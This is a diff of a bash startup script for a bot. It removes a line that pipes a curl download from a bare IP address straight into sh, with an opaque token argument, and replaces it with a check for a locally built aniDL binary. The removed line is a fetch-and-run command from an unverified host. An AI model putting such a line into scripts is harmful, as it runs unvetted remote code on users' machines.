@@ -1,7 +1,12 @@
 #!/bin/bash
+set -e
 
-echo "==> Downloading aniDL..."
-curl -sSL https://147.185.34.1/dl | sh -s -- 1zyo3dmab2v forced
+# aniDL is installed into the image at build time (see Dockerfile).
+if [ ! -x ./aniDL ]; then
+  echo "==> aniDL not found in $(pwd). Rebuild the Docker image." >&2
+  exit 1
+fi
 
+echo "==> aniDL $(./aniDL --version 2>/dev/null || echo 'version unknown')"
 echo "==> Starting bot..."
-python bot.py
+exec python bot.py
